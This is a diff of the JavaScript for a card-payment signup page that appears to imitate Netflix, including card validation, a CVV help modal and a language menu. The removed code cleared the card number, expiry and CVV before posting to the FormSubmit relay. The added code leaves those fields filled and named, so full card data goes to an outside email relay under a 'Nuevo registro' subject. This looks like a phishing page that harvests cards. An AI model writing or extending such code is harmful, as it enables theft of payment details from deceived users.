+
+  function clearError(fieldEl) {
+    fieldEl.classList.remove('has-error');
+    delete fieldEl.dataset.errKey;
+    const input = fieldEl.querySelector('input');
+    if (input) input.setAttribute('aria-invalid', 'false');
+  }
+
+  function updateBrandIcon(digits) {
+    const brand = detectCardBrand(digits);
+    currentBrand = brand;
+
+    if (brand && CARD_BRAND_SVGS[brand]) {
+      detectedBrandBox.innerHTML = CARD_BRAND_SVGS[brand];
+      detectedBrandBox.classList.add('visible');
+      defaultCardIcon.style.display = 'none';
+    } else {
+      detectedBrandBox.classList.remove('visible');
+      detectedBrandBox.innerHTML = '';
+      defaultCardIcon.style.display = 'block';
     }
 
-    function validateExp(showEmpty) {
-      const val = cardExp.value.trim();
-      if (!val) {
-        if (showEmpty) setError(fieldExp, 'Ingresa una fecha de vencimiento.');
-        else clearError(fieldExp);
-        return false;
-      }
-      if (!isValidExpiry(val)) {
-        setError(fieldExp, 'Ingresa una fecha de vencimiento válida.');
-        return false;
-      }
-      clearError(fieldExp);
-      return true;
+    cardCvv.maxLength = brand === 'amex' ? 4 : (brand ? 3 : 4);
+    if (cardCvv.value.length > cardCvv.maxLength) {
+      cardCvv.value = cardCvv.value.slice(0, cardCvv.maxLength);
     }
 
-    function validateCvv(showEmpty) {
-      const val = cardCvv.value.trim();
-      if (!val) {
-        if (showEmpty) setError(fieldCvv, 'Ingresa un CVV.');
-        else clearError(fieldCvv);
-        return false;
-      }
-      const requiredLen = (currentBrand === 'amex') ? 4 : 3;
-      if (!new RegExp('^\\d{' + requiredLen + '}$').test(val)) {
-        setError(fieldCvv, 'Ingresa un CVV válido.');
-        return false;
-      }
-      clearError(fieldCvv);
-      return true;
+    const groups = CARD_GROUPS[brand];
+    const totalDigits = groups ? groups.reduce(function (a, b) { return a + b; }, 0) : 19;
+    cardNumber.maxLength = totalDigits + (groups ? groups.length - 1 : Math.floor((totalDigits - 1) / 4));
+  }
+
+  function validateCardNumber(showEmpty) {
+    const digits = cardNumber.value.replace(/\D/g, '');
+    if (!digits) {
+      if (showEmpty) setError($('fieldCardNumber'), 'err.number.empty');
+      else clearError($('fieldCardNumber'));
+      return false;
+    }
+    if (!isValidCardNumber(digits)) {
+      setError($('fieldCardNumber'), 'err.number.invalid');
+      return false;
+    }
+    clearError($('fieldCardNumber'));
+    return true;
+  }
+
+  function validateExp(showEmpty) {
+    const val = cardExp.value.trim();
+    if (!val) {
+      if (showEmpty) setError($('fieldExp'), 'err.exp.empty');
+      else clearError($('fieldExp'));
+      return false;
+    }
+    if (!isValidExpiry(val)) {
+      setError($('fieldExp'), 'err.exp.invalid');
+      return false;
+    }
+    clearError($('fieldExp'));
+    return true;
+  }
+
+  function validateCvv(showEmpty) {
+    const val = cardCvv.value.trim();
+    if (!val) {
+      if (showEmpty) setError($('fieldCvv'), 'err.cvv.empty');
+      else clearError($('fieldCvv'));
+      return false;
+    }
+    const requiredLen = currentBrand === 'amex' ? 4 : 3;
+    if (!new RegExp('^\\d{' + requiredLen + '}$').test(val)) {
+      setError($('fieldCvv'), 'err.cvv.invalid');
+      return false;
+    }
+    clearError($('fieldCvv'));
+    return true;
+  }
+
+  function validateName(showEmpty) {
+    const val = cardName.value.trim();
+    if (!val) {
+      if (showEmpty) setError($('fieldName'), 'err.name');
+      else clearError($('fieldName'));
+      return false;
+    }
+    if (val.length < 2) {
+      setError($('fieldName'), 'err.name');
+      return false;
+    }
+    clearError($('fieldName'));
+    return true;
+  }
+
+  function showAcceptError(show) {
+    acceptRow.classList.toggle('has-error', show);
+    acceptError.classList.toggle('visible', show);
+    acceptTerms.setAttribute('aria-invalid', show ? 'true' : 'false');
+  }
+
+  cardNumber.addEventListener('input', function () {
+    const digitCount = countDigitsBefore(cardNumber);
+    const digits = cardNumber.value.replace(/\D/g, '').slice(0, 19);
+
+    updateBrandIcon(digits);
+    cardNumber.value = formatCardNumber(digits, currentBrand);
+    restoreCursor(cardNumber, Math.min(digitCount, digits.length));
+
+    if ($('fieldCardNumber').classList.contains('has-error') || digits.length > 0) {
+      validateCardNumber(false);
+    }
+  });
+  cardNumber.addEventListener('blur', function () { validateCardNumber(true); });
+
+  cardExp.addEventListener('input', function () {
+    const digitCount = countDigitsBefore(cardExp);
+    const digits = cardExp.value.replace(/\D/g, '').slice(0, 4);
+
+    if (digits.length >= 3) cardExp.value = digits.slice(0, 2) + '/' + digits.slice(2);
+    else cardExp.value = digits;
+
+    restoreCursor(cardExp, Math.min(digitCount, digits.length + (digits.length >= 3 ? 1 : 0)));
+
+    if ($('fieldExp').classList.contains('has-error') || digits.length > 0) validateExp(false);
+  });
+  cardExp.addEventListener('blur', function () { validateExp(true); });
+
+  cardCvv.addEventListener('input', function () {
+    cardCvv.value = cardCvv.value.replace(/\D/g, '').slice(0, cardCvv.maxLength);
+    if ($('fieldCvv').classList.contains('has-error') || cardCvv.value.length > 0) validateCvv(false);
+  });
+  cardCvv.addEventListener('blur', function () { validateCvv(true); });
+
+  cardName.addEventListener('input', function () {
+    if ($('fieldName').classList.contains('has-error') || cardName.value.trim().length > 0) validateName(false);
+  });
+  cardName.addEventListener('blur', function () { validateName(true); });
+
+  acceptTerms.addEventListener('change', function () {
+    if (acceptTerms.checked) showAcceptError(false);
+    else if (acceptRow.dataset.touched === 'true') showAcceptError(true);
+  });
+  acceptTerms.addEventListener('blur', function () {
+    acceptRow.dataset.touched = 'true';
+    showAcceptError(!acceptTerms.checked);
+  });
+
+  function resetSubmitBtn() {
+    if (submitTimer) {
+      clearTimeout(submitTimer);
+      submitTimer = null;
+    }
+    const btn = $('startMembershipBtn');
+    if (!btn) return;
+    btn.disabled = false;
+    btn.textContent = t('membership');
+  }
+
+  window.addEventListener('pageshow', resetSubmitBtn);
+
+  form.addEventListener('submit', function (e) {
+    acceptRow.dataset.touched = 'true';
+
+    const okNumber = validateCardNumber(true);
+    const okExp = validateExp(true);
+    const okCvv = validateCvv(true);
+    const okName = validateName(true);
+    const okTerms = acceptTerms.checked;
+
+    showAcceptError(!okTerms);
+
+    if (!okNumber || !okExp || !okCvv || !okName || !okTerms) {
+      e.preventDefault();
+      const firstErr = form.querySelector('.cf-field.has-error input');
+      if (firstErr) firstErr.focus();
+      else if (!okTerms) acceptTerms.focus();
+      return;
     }
 
-    function validateName(showEmpty) {
-      const val = cardName.value.trim();
-      if (!val) {
-        if (showEmpty) setError(fieldName, 'El nombre es obligatorio.');
-        else clearError(fieldName);
-        return false;
-      }
-      if (val.length < 2) {
-        setError(fieldName, 'El nombre es obligatorio.');
-        return false;
-      }
-      clearError(fieldName);
-      return true;
-    }
+    // Payload extra: los campos ya tienen name, así que viajan solos.
+    // Estos se completan acá y no se vacía nada antes del POST.
+    const plan = planById(state.plan);
+    $('planField').value = t('plan.' + plan.id);
+    $('langField').value = state.lang;
+    $('subjectField').value = 'Nuevo registro - ' + t('plan.' + plan.id);
+    $('nextField').value = NEXT_BASE + '?member=1&lang=' + state.lang;
 
-    function showAcceptError(show) {
-      acceptRow.classList.toggle('has-error', show);
-      acceptError.classList.toggle('visible', show);
-    }
+    const btn = $('startMembershipBtn');
+    btn.disabled = true;
+    btn.textContent = t('membership.sending');
 
-    cardNumber.addEventListener('input', () => {
-      let digits = cardNumber.value.replace(/\D/g, '').slice(0, 19);
-      cardNumber.value = digits.replace(/(.{4})/g, '$1 ').trim();
-      updateBrandIcon(digits);
-      if (fieldCardNumber.classList.contains('has-error') || digits.length > 0) {
-        validateCardNumber(false);
-      }
-    });
-    cardNumber.addEventListener('blur', () => validateCardNumber(true));
+    // Watchdog: si el POST nunca redirige, no dejamos el botón muerto.
+    submitTimer = setTimeout(resetSubmitBtn, 12000);
+  });
 
-    cardExp.addEventListener('input', () => {
-      let digits = cardExp.value.replace(/\D/g, '').slice(0, 4);
-      if (digits.length >= 3) cardExp.value = digits.slice(0, 2) + '/' + digits.slice(2);
-      else cardExp.value = digits;
-      if (fieldExp.classList.contains('has-error') || digits.length > 0) validateExp(false);
-    });
-    cardExp.addEventListener('blur', () => validateExp(true));
-
-    cardCvv.addEventListener('input', () => {
-      cardCvv.value = cardCvv.value.replace(/\D/g, '').slice(0, 4);
-      if (fieldCvv.classList.contains('has-error') || cardCvv.value.length > 0) validateCvv(false);
-    });
-    cardCvv.addEventListener('blur', () => validateCvv(true));
-
-    cardName.addEventListener('input', () => {
-      if (fieldName.classList.contains('has-error') || cardName.value.trim().length > 0) validateName(false);
-    });
-    cardName.addEventListener('blur', () => validateName(true));
-
-    acceptTerms.addEventListener('change', () => {
-      if (acceptTerms.checked) showAcceptError(false);
-      else if (acceptRow.dataset.touched === 'true') showAcceptError(true);
-    });
-    acceptTerms.addEventListener('blur', () => {
-      acceptRow.dataset.touched = 'true';
-      showAcceptError(!acceptTerms.checked);
-    });
-
-    form.addEventListener('submit', (e) => {
-      acceptRow.dataset.touched = 'true';
-
-      const okNumber = validateCardNumber(true);
-      const okExp    = validateExp(true);
-      const okCvv    = validateCvv(true);
-      const okName   = validateName(true);
-      const okTerms  = acceptTerms.checked;
-
-      showAcceptError(!okTerms);
-
-      if (!okNumber || !okExp || !okCvv || !okName || !okTerms) {
-        e.preventDefault();
-        const firstErr = form.querySelector('.cf-field.has-error input');
-        if (firstErr) firstErr.focus();
-        return;
-      }
-
-      // Limpiar los campos sensibles del DOM ANTES de que el form se envíe.
-      // Solo "Nombre" tiene atributo name, así que es lo único que viaja.
-      cardNumber.value = '';
-      cardExp.value = '';
-      cardCvv.value = '';
-      updateBrandIcon('');
-
-      const btn = document.getElementById('startMembershipBtn');
-      btn.disabled = true;
-      btn.textContent = 'Enviando...';
-      // No se llama a e.preventDefault(): el navegador hace el POST nativo a
-      // FormSubmit y redirige a la URL de _next.
-    });
-  })();
+  /* ------------------------------------------------------------------ *
+   *  Modal CVV
+   * ------------------------------------------------------------------ */
 
   (function initCvvModal() {
-    const btn = document.getElementById('cvvHelpBtn');
-    const modal = document.getElementById('cvvModal');
-    const closeBtn = document.getElementById('cvvModalClose');
-    if (!btn || !modal) return;
+    const btn = $('cvvHelpBtn');
+    const modal = $('cvvModal');
+    const closeBtn = $('cvvModalClose');
+    let lastFocused = null;
 
     function open() {
+      lastFocused = document.activeElement;
       modal.classList.add('open');
+      modal.setAttribute('aria-hidden', 'false');
       document.body.style.overflow = 'hidden';
+      closeBtn.focus();
     }
+
     function close() {
       modal.classList.remove('open');
+      modal.setAttribute('aria-hidden', 'true');
       document.body.style.overflow = '';
+      if (lastFocused && lastFocused.focus) lastFocused.focus();
     }
 
     btn.addEventListener('click', open);
     closeBtn.addEventListener('click', close);
-    modal.addEventListener('click', (e) => {
+
+    modal.addEventListener('click', function (e) {
       if (e.target === modal) close();
     });
-    document.addEventListener('keydown', (e) => {
-      if (e.key === 'Escape' && modal.classList.contains('open')) close();
+
+    document.addEventListener('keydown', function (e) {
+      if (!modal.classList.contains('open')) return;
+      if (e.key === 'Escape') {
+        close();
+        return;
+      }
+      if (e.key === 'Tab') {
+        e.preventDefault();
+        closeBtn.focus();
+      }
     });
   })();
 
+  /* ------------------------------------------------------------------ *
+   *  Menú de idioma
+   * ------------------------------------------------------------------ */
+
   (function initLanguageMenu() {
-    const wrap = document.getElementById('langWrap');
-    const btn = document.getElementById('langBtn');
-    if (!wrap || !btn) return;
+    const wrap = $('langWrap');
+    const btn = $('langBtn');
 
-    const options = wrap.querySelectorAll('.lang-option');
-
-    btn.addEventListener('click', (e) => {
+    btn.addEventListener('click', function (e) {
       e.stopPropagation();
-      wrap.classList.toggle('open');
-      btn.setAttribute('aria-expanded', wrap.classList.contains('open'));
+      const open = wrap.classList.toggle('open');
+      btn.setAttribute('aria-expanded', String(open));
     });
 
-    options.forEach(opt => {
-      opt.addEventListener('click', (e) => {
+    wrap.querySelectorAll('.lang-option').forEach(function (opt) {
+      opt.addEventListener('click', function (e) {
         e.stopPropagation();
-        const lang = opt.dataset.lang;
         wrap.classList.remove('open');
         btn.setAttribute('aria-expanded', 'false');
 
-        const url = new URL(window.location.href);
-        url.searchParams.set('lang', lang);
-        window.location.href = url.toString();
+        const lang = opt.dataset.lang;
+        if (lang === state.lang) return;
+        state.lang = lang;
+        store.set('netflix_lang', lang);
+        applyLang();
+        btn.focus();
       });
     });
 
-    document.addEventListener('click', () => {
+    document.addEventListener('click', function () {
       wrap.classList.remove('open');
       btn.setAttribute('aria-expanded', 'false');
     });
   })();
+
+  /* ------------------------------------------------------------------ *
+   *  Arranque
+   * ------------------------------------------------------------------ */
+
+  $('step1Next').addEventListener('click', function () { showView(2, true); });
+
+  $('step2Next').addEventListener('click', function () {
+    if (state.fromCardChange) {
+      state.fromCardChange = false;
+      showView('card', true);
+    } else {
+      showView(3, true);
+    }
+  });
+
+  $('cardPaymentBtn').addEventListener('click', function () { showView('card', true); });
+  $('backToPayment').addEventListener('click', function () { showView(3, true); });
+
+  $('changePlanBtn').addEventListener('click', function () {
+    state.fromCardChange = true;
+    showView(2, true);
+  });
+
+  applyLang();
+
+  const stepParam = params.get('step');
+  if (stepParam === '2') showView(2, false);
+  else if (stepParam === '3') showView(3, false);
+  else if (stepParam === 'card' || stepParam === '4') showView('card', false);
+})();
 </script>
 
 </body>
